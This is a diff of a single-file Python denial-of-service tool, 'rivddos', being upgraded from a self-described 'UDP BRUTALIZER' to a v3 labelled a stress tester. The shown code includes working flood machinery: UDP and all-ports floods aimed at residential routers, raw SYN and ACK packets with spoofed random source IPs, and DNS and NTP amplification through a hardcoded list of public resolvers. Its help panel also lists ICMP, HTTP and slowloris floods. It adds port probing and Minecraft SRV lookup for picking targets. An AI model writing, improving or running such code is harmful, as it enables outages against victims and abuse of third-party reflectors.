@@ -1,123 +1,94 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
+"""rivddos v3 — single-file, stdlib-only network stress tester.
+
+Georgian UI, blue-purple neon palette, honest metrics.
+Python 3.9+, Windows and Linux.
 """
-RIVDDOS V2.1  --  UDP BRUTALIZER, SECOND BLOOD
-==============================================
-Pure stdlib. No pystyle, no pip, nothing to install.
-
-What V1 (the original Brutalize) got wrong:
-  * ONE shared socket for all threads -> the kernel serialises it, threads
-    fight each other, throughput plateaus early.
-  * Blocking sendto() -> a full socket buffer parks the thread on a syscall
-    the scheduler has to wake up again.
-  * random.randint() called per packet -> Python-level cost inside the hot loop.
-  * Inflated "Mb/s" display (bytes x8 every 50 ms) that never touches the
-    real syscall result.
-  * No error accounting at all: `except: pass` swallowed everything, so a
-    dead run looked identical to a healthy one.
-
-What V2 did instead:
-  * N worker PROCESSES (no GIL) x N non-blocking sockets each = real
-    parallelism, kernel receives from many descriptors at once.
-  * Large SO_SNDBUF per socket.
-  * Payload ring pre-built once per worker, zero allocation in the loop.
-  * Port ring pre-built once, zero randint() in the loop.
-  * Honest counters: ok / would-block drops / refused / errors, split apart.
-  * Peak and health verdict, so a stall is visible in the first second.
-
-What V2.1 fixes on top of that:
-  * WINDOWS UDP RESET BUG (the reason a residential IP looked undosable).
-    An ICMP port-unreachable comes back as WSAECONNRESET (10054) on Windows,
-    Python raises ConnectionResetError, and V2 only caught
-    ConnectionRefusedError -> the socket was closed and reopened on every
-    single packet. Now SIO_UDP_CONNRESET is cleared on the socket, and both
-    reset and refused errors are counted without ever tearing the socket down.
-  * PORT PREFLIGHT. Before flooding, ~21 common ports are probed over TCP.
-    A home router shows "everything closed" instead of silently doing nothing.
-  * ALL-PORTS FALLBACK. If nothing is open, all-ports UDP is chosen
-    automatically: the router has to translate each unique destination port,
-    which is exactly where a residential CPE stalls.
-  * ANY ADDRESS FORM: hostname, IPv4, IPv6, host:port and CIDR (a CIDR hands
-    out a different address per packet, i.e. more NAT entries).
-  * Per-socket address cursor with a prime stride, so two workers never walk
-    the same ring in lockstep.
-
-Usage:
-    python rivddos_v2.py
-    python rivddos_v2.py --ip 1.2.3.4 --port 80 --time 30
-    python rivddos_v2.py -y --ip example.com --port 443
-    python rivddos_v2.py --probe-only --ip 1.2.3.4
-    python rivddos_v2.py -y                 # all maximum defaults, instant
-
-Press Enter on every prompt for maximum settings.
-"""
+from __future__ import annotations
 
 import argparse
-import array
 import ctypes
 import ipaddress
-import math
-import multiprocessing as mp
 import os
 import random
+import re
+import signal
 import socket
+import ssl
+import struct
 import sys
-import threading
 import time
+import multiprocessing as mp
+from threading import Thread
 
-# ── palette ──────────────────────────────────────────────────────────────────
-ESC = "\033["
-RESET = ESC + "0m"
-BOLD = ESC + "1m"
-DIM = ESC + "2m"
+VERSION = "3.0.0"
+IS_WIN = os.name == "nt"
+CORES = os.cpu_count() or 4
+MTU = 1472
+MAX_SIZE = 65507
+SND_BUF = 4 << 20
+RING_RAW = 512
+RING_PORTS = 4096
+RAW_VECTORS = ("syn", "ack", "icmp")
+AMP_VECTORS = ("dns", "ntp")
+L7_VECTORS = ("http", "https", "slowloris")
+UNREACH_CODES = {101, 110, 113, 10050, 10051, 10060, 10065}
+PROBE_PORTS = (21, 22, 25, 53, 80, 110, 143, 443, 465, 587, 993, 995,
+               11211, 123, 19132, 25565, 3306, 3389, 3478, 5000, 5120,
+               5432, 6379, 8080, 8443)
+REFLECTORS = ("8.8.8.8", "8.8.4.4", "1.1.1.1", "1.0.0.1", "9.9.9.9",
+              "149.112.112.112", "208.67.220.220", "208.67.222.220",
+              "208.67.222.222", "8.26.56.26", "8.20.247.20", "64.6.64.6",
+              "66.218.64.66", "66.218.64.74", "74.82.42.42",
+              "84.200.69.80", "84.200.70.40", "156.154.70.1",
+              "156.154.71.1", "195.130.130.130")
+UA_POOL = (
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Safari/537.36",
+    "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0 Safari/537.36",
+    "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4 Safari/605.1.15",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_4 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.4 Mobile/15E148 Safari/604.1",
+)
+PATH_POOL = ("/", "/index.html", "/robots.txt", "/favicon.ico",
+             "/api", "/status", "/login", "/admin", "/test", "/wp-admin")
 
-BLUE = (60, 140, 255)
-PURPLE = (185, 90, 255)
-DEEP = (40, 60, 160)
-ICE = (150, 220, 255)
-WARN = (255, 190, 70)
-BAD = (255, 90, 110)
-GOOD = (110, 240, 190)
+# ---------------------------------------------------------------- colours
 
-
-def fg(rgb):
-    return f"{ESC}38;2;{rgb[0]};{rgb[1]};{rgb[2]}m"
-
-
-WHITE = fg((235, 240, 255))
-DARK = fg((110, 120, 165))
-ACC = fg(PURPLE)
-ACC2 = fg(BLUE)
-OKC = fg(GOOD)
-ERRC = fg(BAD)
-WARNC = fg(WARN)
-
-
-def mix(a, b, t):
-    return (
-        int(a[0] + (b[0] - a[0]) * t),
-        int(a[1] + (b[1] - a[1]) * t),
-        int(a[2] + (b[2] - a[2]) * t),
-    )
-
-
-def gradient(text, a=BLUE, b=PURPLE):
-    """Blue -> purple ramp over the visible characters."""
-    out = []
-    vis = [c for c in text if c != " "]
-    n = max(len(vis), 1)
-    k = 0
-    for c in text:
-        if c == " ":
-            out.append(c)
-            continue
-        out.append(fg(mix(a, b, k / n)) + c)
-        k += 1
-    return "".join(out) + RESET
+BANNER = (
+    "██████╗ ██╗██╗   ██╗██████╗ ██████╗  ██████╗ ███████╗",
+    "██╔══██╗██║██║   ██║██╔══██╗██╔══██╗██╔═══██╗██╔════╝",
+    "██████╔╝██║██║   ██║██║  ██║██║  ██║██║   ██║███████╗",
+    "██╔══██╗██║╚██╗ ██╔╝██║  ██║██║  ██║██║   ██║╚════██║",
+    "██║  ██║██║ ╚████╔╝ ██████╔╝██████╔╝╚██████╔╝███████║",
+    "╚═╝  ╚═╝╚═╝  ╚═══╝  ╚═════╝ ╚═════╝  ╚═════╝ ╚══════╝",
+)
+TAGLINE = "rivddos v" + VERSION + " · single file · stdlib only"
 
 
-def vt_on():
-    if os.name == "nt":
+class C:
+    on = False
+
+
+def _paint(t, code):
+    return f"\033[{code}m{t}\033[0m" if C.on else t
+
+
+def c(text, code):
+    return _paint(str(text), code)
+
+
+CYAN = "38;2;80;220;255"
+BLUE = "38;2;60;140;255"
+PURPLE = "38;2;170;80;255"
+VIOLET = "38;2;220;140;255"
+DIM = "2"
+BOLD = "1"
+
+
+def setup_color(force_off=False):
+    C.on = (not force_off) and sys.stdout.isatty() \
+        and not os.environ.get("NO_COLOR")
+    if C.on and IS_WIN:
         try:
             k = ctypes.windll.kernel32
             h = k.GetStdHandle(-11)
@@ -125,753 +96,1241 @@ def vt_on():
             if k.GetConsoleMode(h, ctypes.byref(mode)):
                 k.SetConsoleMode(h, mode.value | 0x0004)
         except Exception:
-            pass
+            C.on = False
+
+
+def set_title(title):
     try:
-        sys.stdout.reconfigure(encoding="utf-8")
+        if IS_WIN:
+            ctypes.windll.kernel32.SetConsoleTitleW(title)
+        else:
+            sys.stdout.write(f"\033]0;{title}\033\\")
+            sys.stdout.flush()
     except Exception:
         pass
 
 
-def title(s):
-    if os.name == "nt":
-        try:
-            ctypes.windll.kernel32.SetConsoleTitleW(s)
-            return
-        except Exception:
-            pass
-    try:
-        sys.stdout.write(f"{ESC}]0;{s}\a")
-    except Exception:
-        pass
+def cursor_hide():
+    if C.on:
+        sys.stdout.write("\033[?25l")
+        sys.stdout.flush()
 
 
-# ── ASCII ────────────────────────────────────────────────────────────────────
-LOGO = r"""
-    ██████╗ ██╗██╗   ██╗██████╗ ██████╗  ██████╗ ███████╗
-    ██╔══██╗██║██║   ██║██╔══██╗██╔══██╗██╔═══██╗██╔════╝
-    ██████╔╝██║██║   ██║██║  ██║██║  ██║██║   ██║███████╗
-    ██╔══██╗██║╚██╗ ██╔╝██║  ██║██║  ██║██║   ██║╚════██║
-    ██║  ██║██║ ╚████╔╝ ██████╔╝██████╔╝╚██████╔╝███████║
-    ╚═╝  ╚═╝╚═╝  ╚═══╝  ╚═════╝ ╚═════╝  ╚═════╝ ╚══════╝
-"""
+def cursor_show():
+    if C.on:
+        sys.stdout.write("\033[?25h")
+        sys.stdout.flush()
 
 
 def banner():
-    os.system("cls" if os.name == "nt" else "clear")
-    title("RIVDDOS V2.1 — UDP BRUTALIZER")
+    n = max(len(l) for l in BANNER)
+    c1, c2 = (0, 180, 255), (170, 60, 255)
     print()
-    for line in LOGO.strip("\n").splitlines():
-        print("  " + gradient(line, ICE, PURPLE))
+    for line in BANNER:
+        if not C.on:
+            print(line)
+            continue
+        out = []
+        for i, ch in enumerate(line):
+            if ch == " ":
+                out.append(" ")
+                continue
+            t = i / max(n - 1, 1)
+            r = int(c1[0] + (c2[0] - c1[0]) * t)
+            g = int(c1[1] + (c2[1] - c1[1]) * t)
+            b = int(c1[2] + (c2[2] - c1[2]) * t)
+            out.append(f"\033[38;2;{r};{g};{b}m{ch}")
+        print("".join(out) + "\033[0m")
+    print(c(TAGLINE, DIM))
     print()
-    print("  " + gradient(" ".join("▰" for _ in range(46)), BLUE, PURPLE))
-    print("  " + fg(DEEP) + BOLD + "UDP BRUTALIZER  ·  V2.1  ·  SECOND BLOOD" + RESET)
-    print(
-        "  "
-        + DARK
-        + f"python {sys.version_info.major}.{sys.version_info.minor}"
-        + f"  ·  {mp.cpu_count()} cores  ·  stdlib only"
-        + RESET
-    )
-    print("  " + gradient(" ".join("▰" for _ in range(46)), PURPLE, BLUE))
-    print()
 
 
-def row(label, value, color=WHITE):
-    print(f"   {DARK}{label:<22}{RESET}{color}{value}{RESET}")
+# ---------------------------------------------------------------- UI helpers
+
+def ask(prompt, default=""):
+    try:
+        v = input(prompt).strip()
+    except EOFError:
+        return default
+    return v if v != "" else default
 
 
-def bar(frac, width=34):
-    frac = 0.0 if frac < 0 else (1.0 if frac > 1 else frac)
-    fill = int(frac * width)
-    body = "█" * fill
-    return gradient(body, ICE, PURPLE) + DARK + "░" * (width - fill) + RESET
+def ask_int(prompt, default, lo, hi):
+    v = ask(prompt, default=str(default))
+    try:
+        n = int(v)
+    except ValueError:
+        return default
+    return max(lo, min(hi, n))
 
 
-def human(n):
-    if n >= 1_000_000_000:
-        return f"{n / 1_000_000_000:.2f}G"
-    if n >= 1_000_000:
-        return f"{n / 1_000_000:.2f}M"
-    if n >= 1_000:
-        return f"{n / 1_000:.1f}k"
+def center(text):
+    try:
+        w = os.get_terminal_size().columns
+    except OSError:
+        return text
+    return "\n".join(" " * max(0, (w - len(l)) // 2) + l for l in text.split("\n"))
+
+
+def fmt(n):
+    if n >= 1000000:
+        return f"{n / 1000000:.2f}M"
+    if n >= 1000:
+        return f"{n / 1000:.1f}k"
     return str(n)
 
 
-def gb(n):
-    return f"{n / 1_000_000_000:.2f}"
+PORT_LEGEND = (
+    "  22 ssh · 25 smtp · 53 dns · 80 http · 443 https · 123 ntp\n"
+    "  3306 mysql · 3389 rdp · 5120 minecraft-java(custom) · 5432 postgres\n"
+    "  6379 redis · 8080 alt-http · 11211 memcached · 19132 bedrock(udp)\n"
+    "  25565 minecraft-java · 27015 goldsrc · 27017 mongo · 3478 stun(udp)"
+)
+
+HELP_PANEL = (
+    "  ── ვექტორები ─────────────────────────────────────────────\n"
+    "  udp        L4   ღია UDP პორტი ან სახლის მისამართი (ყველა დახურული)\n"
+    "  udp-all    L4   შემთხვევითი პორტი ყოველ პაკეტზე — NAT-ცხრილის ზეწოლა\n"
+    "  syn        L4*  TCP SYN — Java Minecraft, ღია TCP სერვისი\n"
+    "  ack        L4*  TCP ACK — stateful firewall-ის გარშემო\n"
+    "  icmp       L3*  echo — ჰოსტის პასუხის ზეწოლა\n"
+    "  dns        AMP  DNS რეფლექტორები (:53)\n"
+    "  ntp        AMP  NTP monlist (:123) — ბევრ სერვერზე გამორთულია\n"
+    "  http       L7   სერვერის მუშა გზა, ღია 80/8080\n"
+    "  https      L7   იგივე 443/8443-ზე, TLS-ით\n"
+    "  slowloris  L7   დაცული კავშირები — ნაკლებ სტრიქონიან სერვერზე\n"
+    "  (* root / Administrator სჭირდება)\n"
+    + PORT_LEGEND
+)
 
 
-# ── address parsing ──────────────────────────────────────────────────────────
-# Common service ports, used only for the preflight probe.
-COMMON_PORTS = [
-    (21, "ftp"), (22, "ssh"), (23, "telnet"), (25, "smtp"), (53, "dns"),
-    (80, "http"), (110, "pop3"), (143, "imap"), (443, "https"), (445, "smb"),
-    (587, "smtp"), (993, "imaps"), (995, "pop3s"), (3306, "mysql"),
-    (3389, "rdp"), (5432, "postgres"), (6379, "redis"), (8080, "http-alt"),
-    (8443, "https-alt"), (25565, "minecraft"), (27015, "srcds"),
-]
-
-CIDR_CAP = 512          # addresses kept out of a CIDR
-
-
-class TargetError(Exception):
-    pass
+def suggest_vector(port):
+    if port in (80, 443, 8080, 8443):
+        return "http"
+    if port in (25565, 27015, 3478, 11211, 19132, 5000, 5120, 25575):
+        if port in (5120, 25575):
+            return "syn"
+        return "udp"
+    if port in (22, 3306, 6379, 3389, 5432, 27017):
+        return "syn"
+    return "udp"
 
 
-def _resolve(host, family):
-    """Hostname -> list of addresses. Raises TargetError with a clear reason."""
-    try:
-        info = socket.getaddrinfo(host, 0, family, socket.SOCK_DGRAM)
-    except socket.gaierror as e:
-        if family == socket.AF_INET6:
-            raise TargetError(f"no IPv6 address for {host}") from e
-        raise TargetError(f"cannot resolve {host}") from e
-    out = []
-    for item in info:
-        a = item[4][0]
-        if a not in out:
-            out.append(a)
-    if not out:
-        raise TargetError(f"no address for {host}")
-    return out
+def clear_lines(n):
+    if C.on:
+        sys.stdout.write(f"\033[{n}A\033[J")
+        sys.stdout.flush()
 
 
-def parse_target(raw, default_port=None):
-    """
-    Accepts: IPv4, IPv6, hostname, host:port, [v6]:port, v4/cidr, v6/cidr.
-    Returns dict(family, ips, port, cidr, shown, total).
-    """
-    s = (raw or "").strip()
-    if not s:
-        raise TargetError("empty target")
+# ---------------------------------------------------------------- target parsing
 
-    port = default_port
-    host = s
+class Target:
+    def __init__(self):
+        self.addr = None          # string usable in socket calls
+        self.addr6 = None         # IPv6 literal when family is 6
+        self.family = socket.AF_INET
+        self.port = None          # int or None
+        self.host = None          # original hostname (for SNI)
+        self.is_host = False
+        self.addrs = None         # list[str] when CIDR (rotate per packet)
+        self.label = ""
 
-    # [v6]:port  /  v4:port  /  host:port
-    if s.startswith("["):
-        end = s.find("]")
-        if end < 0:
-            raise TargetError("unclosed [ ] in target")
-        host = s[1:end]
-        rest = s[end + 1:]
-        if rest.startswith(":"):
-            tail = rest[1:]
-            if not tail.isdigit():
-                raise TargetError("port after : is not a number")
-            port = int(tail)
-        elif rest:
-            raise TargetError("garbage after ]")
-    elif s.count(":") == 1:
-        h, _, tail = s.partition(":")
-        if tail.isdigit():
-            host, port = h, int(tail)
-        elif tail:
-            raise TargetError("port after : is not a number")
 
-    if port is not None and not (1 <= port <= 65535):
-        raise TargetError("port must be 1-65535")
-
-    # CIDR / range
-    if "/" in host:
+def parse_target(raw):
+    t = Target()
+    raw = raw.strip().strip('"').strip("'")
+    if not raw:
+        return None
+    if "/" in raw and not raw.startswith("["):
         try:
-            net = ipaddress.ip_network(host, strict=False)
-        except ValueError as e:
-            raise TargetError(f"bad network {host}") from e
-        hosts = list(net.hosts()) or [net.network_address]
-        family = socket.AF_INET6 if net.version == 6 else socket.AF_INET
-        ips = [str(h) for h in hosts[:CIDR_CAP]]
-        return {"family": family, "ips": ips, "port": port,
-                "cidr": True, "shown": len(ips), "total": len(hosts)}
-
-    # literal address?
-    try:
-        addr = ipaddress.ip_address(host)
-    except ValueError:
-        addr = None
-
-    if addr is not None:
-        family = socket.AF_INET6 if addr.version == 6 else socket.AF_INET
-        return {"family": family, "ips": [str(addr)], "port": port,
-                "cidr": False, "shown": 1, "total": 1}
-
+            net = ipaddress.ip_network(raw, strict=False)
+        except ValueError:
+            return None
+        if net.num_addresses > 4096:
+            print(c(" CIDR ძალიან დიდია (მაქს. 4096 მისამართი).", CYAN))
+            return None
+        t.addrs = [str(x) for x in net.hosts()[:4096]]
+        t.addr = t.addrs[0]
+        t.family = socket.AF_INET6 if net.version == 6 else socket.AF_INET
+        t.label = raw
+        return t
+    m = re.match(r"^\[(.+)\](?::(\d+))?$", raw)
+    if m:
+        ip, p = m.group(1), m.group(2)
+        try:
+            ipaddress.ip_address(ip)
+        except ValueError:
+            return None
+        t.addr = ip
+        t.addr6 = ip
+        t.family = socket.AF_INET6
+        t.port = int(p) if p else None
+        t.label = ip + (":" + p if p else "")
+        return t
+    if ":" in raw and raw.count(":") == 1:
+        h, p = raw.rsplit(":", 1)
+        try:
+            port = int(p)
+        except ValueError:
+            return None
+        raw = h
+        t.port = port
+    if re.match(r"^\d{1,3}(\.\d{1,3}){3}$", raw):
+        try:
+            ipaddress.ip_address(raw)
+        except ValueError:
+            return None
+        t.addr = raw
+        t.label = raw
+        return t
+    if ":" in raw:
+        try:
+            ipaddress.ip_address(raw)
+        except ValueError:
+            return None
+        t.addr = raw
+        t.addr6 = raw
+        t.family = socket.AF_INET6
+        t.label = raw
+        return t
     # hostname
-    family = socket.AF_UNSPEC
-    if os.environ.get("RIVDDOS_IPV6") == "1":
-        family = socket.AF_INET6
-    ips = _resolve(host, family)
-    if family == socket.AF_UNSPEC and len(ips) > 1:
-        # keep the family of the first answer, one address is enough
-        first = ips[0]
-        v6 = ":" in first
-        ips = [a for a in ips if (":" in a) == v6]
-    return {"family": socket.AF_INET6 if ":" in ips[0] else socket.AF_INET,
-            "ips": ips, "port": port, "cidr": False,
-            "shown": len(ips), "total": len(ips)}
+    t.host = raw
+    t.is_host = True
+    t.label = raw
+    return t
 
 
-# ── preflight probe ──────────────────────────────────────────────────────────
-def probe(ip, family, timeout=0.35, ports=None):
-    """TCP connect scan of the common ports. Returns {port: bool}."""
-    ports = ports or [p for p, _ in COMMON_PORTS]
-    result = {p: False for p in ports}
-    lock = threading.Lock()
-
-    def one(p):
+def resolve(t: Target):
+    if t.addr:
+        return True
+    infos = None
+    for fam in (socket.AF_INET, socket.AF_INET6):
         try:
-            s = socket.socket(family, socket.SOCK_STREAM)
-            s.settimeout(timeout)
-            try:
-                rc = s.connect_ex((ip, p))
-            finally:
-                s.close()
-            with lock:
-                result[p] = (rc == 0)
+            infos = socket.getaddrinfo(t.host, 0, fam, socket.SOCK_STREAM)
+        except socket.gaierror:
+            continue
+        if infos:
+            break
+    if not infos:
+        print(c(f" hostname ვერ იძებნება: {t.host}", CYAN))
+        return False
+    t.addr = infos[0][4][0]
+    t.family = infos[0][0]
+    if t.family == socket.AF_INET6:
+        t.addr6 = t.addr
+    print(c(f"  {t.host} → {t.addr}", DIM))
+    return True
+
+
+# ---------------------------------------------------------------- SRV lookup
+
+def _resolvers():
+    try:
+        for line in open("/etc/resolv.conf"):
+            if line.startswith("nameserver "):
+                return [line.split()[1]]
+    except OSError:
+        pass
+    return ["8.8.8.8", "1.1.1.1"]
+
+
+def _dns_read_name(buf, pos):
+    labels = []
+    jumped_to = None
+    n = len(buf)
+    while pos < n:
+        b = buf[pos]
+        if b & 0xC0:
+            if jumped_to is None:
+                jumped_to = pos + 2
+            if pos + 1 >= n:
+                return None
+            pos = (b & 0x3F) | (buf[pos + 1] << 8)
+            continue
+        if b == 0:
+            break
+        labels.append(buf[pos + 1:pos + 1 + b].decode("latin1"))
+        pos += 1 + b
+    if jumped_to is not None:
+        return ".".join(labels), jumped_to
+    return ".".join(labels), pos + 1
+
+
+def _dns_query(name, qtype, timeout=1.5):
+    tid = random.randint(0, 65535)
+    qname = b"".join(bytes([len(p)]) + p.encode("latin1")
+                     for p in name.split(".")) + b"\x00"
+    pkt = struct.pack("!HHHHHH", tid, 0x0100, 1, 0, 0, 0) + qname \
+        + struct.pack("!HH", qtype, 1)
+    for r in _resolvers():
+        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+        s.settimeout(timeout)
+        try:
+            s.sendto(pkt, (r, 53))
+            data = s.recvfrom(4096)[0]
         except OSError:
-            pass
+            s.close()
+            continue
+        s.close()
+        if len(data) < 12:
+            continue
+        _tid, flags, qd, an, _ns, _ar = struct.unpack("!HHHHHH", data[:12])
+        if _tid != tid or an == 0:
+            continue
+        pos = 12
+        for _ in range(qd):
+            _nm, pos = _dns_read_name(data, pos) or (None, len(data))
+            pos += 4
+        for _ in range(an):
+            _nm, pos = _dns_read_name(data, pos) or (None, len(data))
+            rtype, rclass, _ttl, rdlen = struct.unpack("!HHIH", data[pos:pos + 10])
+            pos += 10
+            rdata = data[pos:pos + rdlen]
+            pos += rdlen
+            if rtype == 33 and len(rdata) >= 12:
+                pri, port, _w = struct.unpack("!HHH", rdata[:6])
+                tname, _ = _dns_read_name(rdata, 6) or (None, 0)
+                if tname:
+                    return tname, port, pri
+    return None
 
-    threads = [threading.Thread(target=one, args=(p,), daemon=True) for p in ports]
-    for t in threads:
-        t.start()
-    for t in threads:
-        t.join(timeout + 0.6)
-    return result
+
+def lookup_srv(host):
+    for qname in (f"_minecraft._tcp.{host}", f"_minecraft._udp.{host}"):
+        r = _dns_query(qname, 33)
+        if r:
+            tname, port, pri = r
+            print(c(f"  SRV: {qname} → {tname}:{port} (pri {pri})", CYAN))
+            return tname, port
+    return None
 
 
-def probe_ports(extra=None):
-    """The probe list, with the user's own port forced in when it is unusual."""
-    ports = [p for p, _ in COMMON_PORTS]
-    if extra and extra not in ports:
-        ports.append(extra)
-    return ports
+# ---------------------------------------------------------------- probe
+
+def probe_ports(addr, ports, timeout=0.35):
+    results = {}
+
+    def hit(p):
+        try:
+            s = socket.create_connection((addr, p), timeout=timeout)
+            s.close()
+            results[p] = True
+        except OSError:
+            results[p] = False
+
+    threads = [Thread(target=hit, args=(p,), daemon=True) for p in ports]
+    for th in threads:
+        th.start()
+    for th in threads:
+        th.join(timeout=timeout + 1.0)
+    return results
 
 
-def show_probe(ip, res, extra=None):
-    names = dict(COMMON_PORTS)
-    if extra:
-        names[extra] = "target"
-    openp = [p for p, ok in res.items() if ok]
-    cells = []
-    for p in sorted(res):
-        nm = names.get(p, "?")
-        if res.get(p):
-            cells.append(f"{OKC}{p}{RESET}{DARK}/{nm}{RESET}")
+def run_probe(t: Target, user_port, timeout=0.35):
+    addr = t.addr if t.addr else (t.host or t.addr)
+    ports = [p for p in PROBE_PORTS if t.family == socket.AF_INET or p < 65536]
+    if user_port and user_port not in ports:
+        ports.append(user_port)
+    print(c(" ზონდ-შემოწმება (0.35 წმ/პორტი, პარალელურად)…", DIM))
+    res = probe_ports(addr, ports, timeout)
+    open_p = [p for p in ports if res.get(p)]
+    closed_p = [p for p in ports if not res.get(p)]
+    if open_p:
+        print(c("  ღია: " + ", ".join(map(str, open_p)), CYAN))
+    else:
+        print(c("  ღია პორტი არაფერია — ყველა დახურულია", CYAN))
+    print(c(f"  დახურული: {len(closed_p)} პორტი", DIM))
+    return open_p
+
+
+# ---------------------------------------------------------------- packet builders
+
+def _cksum(data: bytes) -> int:
+    if len(data) % 2:
+        data += b"\x00"
+    s = sum(struct.unpack("!%dH" % (len(data) // 2), data))
+    s = (s >> 16) + (s & 0xFFFF)
+    s += s >> 16
+    return (~s) & 0xFFFF
+
+
+def build_tcp_pkt(dst, dport, flags, spoof=True):
+    sport = random.randint(1024, 65535)
+    seq = random.getrandbits(32)
+    ack = random.getrandbits(32) if flags & 0x10 else 0
+    d = socket.inet_aton(dst)
+    if spoof:
+        s = socket.inet_aton("%d.%d.%d.%d" % (
+            random.randint(1, 254), random.randint(0, 255),
+            random.randint(0, 255), random.randint(1, 254)))
+    else:
+        s = b"\x00\x00\x00\x00"
+    tcp = struct.pack("!HHLLBBHHH", sport, dport, seq, ack,
+                      5 << 4, flags, 65535, 0, 0)
+    ph = s + d + struct.pack("!BBH", 0, 6, len(tcp))
+    ck = _cksum(ph + tcp)
+    tcp = struct.pack("!HHLLBBHHH", sport, dport, seq, ack,
+                      5 << 4, flags, 65535, ck, 0)
+    ip = struct.pack("!BBHHHBBH4s4s", 0x45, 0, len(tcp) + 20,
+                     random.randint(0, 65535), 0, 64, 6, 0, s, d)
+    return ip + tcp
+
+
+def build_icmp(dst, plen):
+    pid = os.getpid() & 0xFFFF
+    seq = random.randint(0, 65535)
+    pay = os.urandom(max(8, min(plen - 8, 512)))
+    hdr = struct.pack("!BBHHH", 8, 0, 0, pid, seq)
+    data = hdr + pay
+    if len(data) % 2:
+        data += b"\x00"
+    ck = _cksum(data)
+    return struct.pack("!BBHHH", 8, 0, ck, pid, seq) + pay
+
+
+def build_dns_query():
+    tid = random.randint(0, 65535)
+    parts = [str(random.randint(10000, 99999))]
+    for _ in range(random.randint(1, 3)):
+        parts.append("".join(random.choices(
+            "abcdefghijklmnopqrstuvwxyz0123456789",
+            k=random.randint(3, 10))))
+    parts.append(random.choice(("com", "net", "org", "io", "ge")))
+    name = ".".join(parts)
+    qname = b"".join(bytes([len(p)]) + p.encode()
+                     for p in name.split(".")) + b"\x00"
+    return struct.pack("!HHHHHH", tid, 0x0100, 1, 0, 0, 0) \
+        + qname + struct.pack("!HH", 255, 1)
+
+
+def build_raw_ring(vector, dst, port, size):
+    if vector == "syn":
+        return [build_tcp_pkt(dst, port, 0x02) for _ in range(RING_RAW)]
+    if vector == "ack":
+        return [build_tcp_pkt(dst, port, 0x10) for _ in range(RING_RAW)]
+    if vector == "icmp":
+        return [build_icmp(dst, size) for _ in range(RING_RAW)]
+    return None
+
+
+def build_amp_ring(vector, amp_target):
+    ntp = b"\x17\x00\x03\x2a" + b"\x00" * 228
+    ring = []
+    for _ in range(RING_RAW):
+        if vector == "dns":
+            if amp_target:
+                dst, port = amp_target, 53
+            else:
+                dst, port = random.choice(REFLECTORS), 53
+            ring.append((build_dns_query(), dst, port))
         else:
-            cells.append(f"{DARK}{p}/{nm}{RESET}")
-    print(f"   {DARK}probe {ip} · {len(openp)} open / {len(res)} checked{RESET}")
-    line = "   "
-    for c in cells:
-        if len(line) + 22 > 100:
-            print(line)
-            line = "   "
-        line += c + "  "
-    if line.strip():
-        print(line)
-    return openp
-
-
-# ── packet ring ──────────────────────────────────────────────────────────────
-STRIDE = 7919
-
-
-def build_port_ring(n, low=1, high=65535):
-    """Pre-shuffled port ring, so the hot loop never calls randint()."""
-    a = array.array("H", range(low, high + 1))
-    random.shuffle(a)
-    ring = array.array("H", (a[i % len(a)] for i in range(n)))
+            if amp_target:
+                dst, port = amp_target, 123
+            else:
+                dst, port = random.choice(REFLECTORS), 123
+            ring.append((ntp, dst, port))
     return ring
 
 
-# ── engine ───────────────────────────────────────────────────────────────────
-SNDBUF = 4 * 1024 * 1024
-BLOBS = 32
-FLUSH = 2048
-NADDR = 8192            # size of the pre-built (ip, port) address ring
-NO_RESET = getattr(socket, "SIO_UDP_CONNRESET", None)
-# Errors that mean "the address is not reachable", not "the socket is dead".
-# Rebuilding the socket for these is pure churn.
-UNREACH = {
-    getattr(os, "ENETUNREACH", 101),
-    getattr(os, "EHOSTUNREACH", 113),
-    getattr(os, "ENETDOWN", 100),
-    getattr(os, "EADDRNOTAVAIL", 99),
-}
+# ---------------------------------------------------------------- kernel tx drops
 
-
-def _new_sock(family):
-    s = socket.socket(family, socket.SOCK_DGRAM)
-    s.setblocking(False)
+def kernel_tx_drops():
+    if not IS_WIN:
+        try:
+            ip_od = udp_sb = 0
+            for line in open("/proc/net/snmp"):
+                f = line.split()
+                if len(f) >= 13 and f[0] == "Ip:":
+                    ip_od = int(f[12])
+                if len(f) >= 7 and f[0] == "Udp:":
+                    udp_sb = int(f[7])
+            return ip_od + udp_sb
+        except (OSError, ValueError, IndexError):
+            return None
     try:
-        s.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, SNDBUF)
+        iphlpapi = ctypes.windll.iphlpapi
+        buf = (ctypes.c_byte * 65536)()
+        ret = iphlpapi.GetIpStatistics(ctypes.byref(buf))
+        if ret != 0:
+            return None
+        n = ctypes.c_uint32.from_buffer(buf, 0).value
+        total = 0
+        for i in range(n):
+            off = 4 + i * 144
+            total += ctypes.c_uint32.from_buffer(buf, off + 136).value
+        return total
+    except Exception:
+        return None
+
+
+# ---------------------------------------------------------------- raw capability
+
+def raw_available():
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_TCP)
+        s.close()
+        return True
     except OSError:
-        pass
-    if NO_RESET is not None:
-        # Windows: stop ICMP port-unreachable surfacing as WSAECONNRESET.
+        return False
+
+
+# ---------------------------------------------------------------- mmsg (Linux, opt-in)
+
+class _Iovec(ctypes.Structure):
+    _fields_ = [("iov_base", ctypes.c_void_p), ("iov_len", ctypes.c_size_t)]
+
+
+class _MsgHdr(ctypes.Structure):
+    _fields_ = [
+        ("msg_name", ctypes.c_void_p), ("msg_namelen", ctypes.c_int),
+        ("msg_iov", ctypes.c_void_p), ("msg_iovlen", ctypes.c_size_t),
+        ("msg_control", ctypes.c_void_p),
+        ("msg_controllen", ctypes.c_size_t), ("msg_flags", ctypes.c_uint),
+    ]
+
+
+class _MMsgHdr(ctypes.Structure):
+    _fields_ = [("msg_hdr", _MsgHdr), ("msg_len", ctypes.c_uint)]
+
+
+def make_mmsg():
+    if IS_WIN or sys.platform != "linux":
+        return None
+    try:
+        lib = ctypes.CDLL("libc.so.6", use_errno=True)
